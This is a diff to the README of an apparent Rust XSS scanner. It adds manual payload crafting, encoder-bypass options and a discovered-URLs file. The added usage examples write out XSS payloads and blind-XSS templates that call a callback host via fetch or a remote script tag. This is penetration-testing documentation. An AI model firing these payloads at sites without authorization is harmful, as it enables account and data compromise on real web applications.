@@ -2,7 +2,7 @@
 
 [![Rust](https://img.shields.io/badge/Rust-stable-orange?logo=rust)](https://rustup.rs)
 [![License: MIT](https://img.shields.io/badge/License-MIT-blue.svg)](LICENSE)
-[![Version](https://img.shields.io/badge/version-0.5.0-green.svg)](Cargo.toml)
+[![Version](https://img.shields.io/badge/version-0.6.0-green.svg)](Cargo.toml)
 
 A fast, single-binary Rust XSS scanner that combines the best techniques
 from Dalfox, XSStrike, kxss/Gxss, Burp DOM Invader, XSS Hunter and
@@ -25,11 +25,12 @@ illegal. The author accepts no liability for misuse.
 | **Multi-context detection** — every context a value lands in (HTML, attribute ×3, script, comment, URL attr, CSS), priority-ordered | XSStrike |
 | Context-aware payload fuzzing across all contexts, confirmed only on verbatim unencoded reflection | XSStrike / Dalfox |
 | **Encoder-bypass rotation** (`--encoders`): raw → HTML-entity → URL → case-toggle → JS-unicode → double-URL → null-byte | Dalfox |
+| **Manual payload crafting** — `--payload` (repeatable), `--payload-file`, `--payload-template` with `{marker}`/`{callback}` placeholders on `scan`/`full`/`domain`, tried **before built-ins** (with encoder rotation when a WAF is detected); `payloads` command crafts variants via `--tag`/`--event`/`--attr`/`--js` and `--encode entity\|url\|double-url\|unicode\|case\|hex` | XSStrike / Dalfox custom payloads |
 | **WAF fingerprinting** (Cloudflare, Akamai, Sucuri, Imperva, AWS WAF, ModSecurity) | XSStrike |
 | GET, **POST form and POST JSON** parameter testing (`--post`, `--json`) | Dalfox |
 | **Header reflection** check — User-Agent / Referer / X-Forwarded-For (`--scan-headers`) | XSS Hunter |
 | **Same-origin crawler** — links, forms, `robots.txt`/`sitemap.xml` seeding, JS-mined API endpoints, concurrent fetching; `--render` loads each page in headless Chrome and collects links/forms from the **post-JS DOM** (SPA routes, JS-injected forms); `--render-interact` also **scrolls + clicks safe buttons/links**; `--depth` / `--include-subdomains` control scope | OWASP ZAP spider |
-| **`domain` sweep** — one domain in, everything tested: deep crawl + robots/sitemap + JS mining + **built-in common-path probing** + **Wayback CDX archive URLs** + **parameter discovery** (common param names, reflection-confirmed), deduped, then **all param'd URLs + GET/POST forms + DOM** scanned with progress + summary | gau/waybackurls + Dalfox + ZAP |
+| **`domain` sweep** — one domain in, everything tested: deep crawl + robots/sitemap + JS mining + **built-in common-path probing** + **Wayback CDX archive URLs** + **parameter discovery** (common param names, reflection-confirmed), deduped, **all discovered URLs saved to `urls.txt` before scanning** (`--urls-out FILE`, `--urls-only` = fetch+save only, `--no-urls-out` to skip), then **all param'd URLs + GET/POST forms + DOM** scanned with progress + summary | gau/waybackurls + Dalfox + ZAP |
 | **Stored-XSS second-order check** (`--stored`, `--stored-url`, `--stored-wait`) — inject marker+payload, re-fetch same + listing pages; listing/admin check pages are **auto-discovered from the crawl** when no `--stored-url` is given; `--verify` confirms execution on the listing page | Dalfox |
 | **Built-in rate limiting** (`--rate-limit N` req/sec token bucket shared across threads; Chrome verify/render/dynamic page loads count one token each) + `--delay` | Dalfox |
 | **DOM taint tracking** — reassignment/`+=`, concat, template literals, array/object members, destructuring, **function parameters + returns, closures**, known-sanitizer awareness + inline event-handler scan + **postMessage origin-check detector (CWE-346)** | Burp DOM Invader (static) |
@@ -76,9 +77,19 @@ xssferret domain example.com --include-subdomains --max-pages 500 --depth 6 \
   --format html --output report.html
 # opt out of pieces: --no-wayback --no-common-paths --no-param-discovery
 # cap targets: --max-scan-targets 100 (default 0 = test everything found)
+# Discovered URLs are saved to urls.txt (one per line, deduped) BEFORE
+# scanning starts; rename it or fetch-only:
+xssferret domain example.com --urls-out found-urls.txt
+xssferret domain example.com --urls-only            # fetch + save urls.txt, no scan
+xssferret domain example.com --urls-only --urls-out recon/urls.txt
+xssferret domain example.com --no-urls-out          # don't write the file
+# …then reuse the saved list any time:
+xssferret scan --list urls.txt --threads 10
 
 # Crawl: map links, forms, robots/sitemap seeds, JS endpoints
+# (also saves discovered URLs to urls.txt; --urls-out FILE / --no-urls-out)
 xssferret crawl "https://target.example/" --max-pages 40
+xssferret crawl "https://target.example/" --urls-out crawl-urls.txt
 # SPA? Render JS in headless Chrome first, politely (5 req/sec max)
 xssferret crawl "https://target.example/" --max-pages 40 --render --rate-limit 5
 
@@ -122,9 +133,28 @@ xssferret listen --port 8000 --tunnel cloudflared   # or --tunnel ngrok
 xssferret scan "https://target.example/feedback?msg=hi" \
   --blind "https://your-id.oast.site" --blind-inject
 
-# Print payloads only (no requests sent)
+# Manual payloads: tried BEFORE built-ins on scan/full/domain
+# (encoder rotation auto-on for them when a WAF is detected)
+xssferret scan "https://target.example/search?q=test" \
+  --payload "<svg onload=alert(1)>" --payload "<details open ontoggle=alert(1)>"
+xssferret scan "https://target.example/search?q=test" --payload-file my-payloads.txt
+xssferret domain example.com --payload-file my-payloads.txt \
+  --payload-template "<svg onload=fetch('{callback}/hit?m={marker}')>" \
+  --blind "https://your-id.oast.site"
+# my-payloads.txt: one payload per line, # comments ok, {marker}/{callback} expand
+
+# Print / craft payloads only (no requests sent)
 xssferret payloads --context attribute_double
 xssferret payloads --context script --blind "https://your-id.oast.site"
+# Craft variants: tag + event + attr + JS body, context breakout prefix
+xssferret payloads --tag svg --event onload --attr "class=x" --js "alert(1)"
+xssferret payloads --tag img --attr "src=x" --context attribute_double
+xssferret payloads --tag details --event ontoggle
+# Encode variants (repeatable): entity|url|double-url|unicode|case|hex
+xssferret payloads --tag svg --encode entity --encode hex
+xssferret payloads --payload "<svg onload=alert(1)>" --encode url
+xssferret payloads --payload-template "<script src={callback}/x.js></script>" \
+  --blind "https://your-id.oast.site" > crafted.txt
 ```
 
 Run `xssferret <command> --help` for all options (`--timeout`, `--delay`,
@@ -136,8 +166,14 @@ Run `xssferret <command> --help` for all options (`--timeout`, `--delay`,
    probing seed a deep crawl; JS endpoints are mined; parameter
    discovery probes each unique path once with ~50 common param names
    (distinct markers, reflection = candidate); everything is deduped
-   (path + param-name set) and **all** param'd URLs, GET/POST forms
-   and DOM surfaces are scanned, with progress and a summary block.
+   (path + param-name set). **All discovered URLs are written to
+   `urls.txt`** (one per line, exact-deduped; `--urls-out FILE` to
+   rename, `--no-urls-out` to skip) right after the crawl and again
+   with parameter/form targets included — always **before scanning**.
+   `--urls-only` stops there: fetch + save, no parameter discovery or
+   scanning, ready for `xssferret scan --list urls.txt`. Otherwise
+   **all** param'd URLs, GET/POST forms and DOM surfaces are scanned,
+   with progress and a summary block.
 1. **Crawl** (optional) — same-origin BFS seeded from `robots.txt` /
    `sitemap.xml`; forms and JS-mined endpoints (`fetch`, `axios`, `$.ajax`,
    XHR, `/api/` paths) are collected for follow-up. `--render` also loads
@@ -219,6 +255,8 @@ Run `xssferret <command> --help` for all options (`--timeout`, `--delay`,
 - [x] Render interaction (`--render-interact` scroll/click)
 - [x] Cross-file DOM taint, stored auto-discovery, Chrome rate-limit counting
 - [x] Blind tunnel helper (`listen --tunnel cloudflared|ngrok`)
+- [x] Discovered-URLs file (`domain`/`crawl --urls-out`, default `urls.txt`; `--urls-only`)
+- [x] Manual payload crafting (`--payload`/`--payload-file`/`--payload-template`, `payloads --tag/--event/--attr/--encode`)
 
 ## License
 
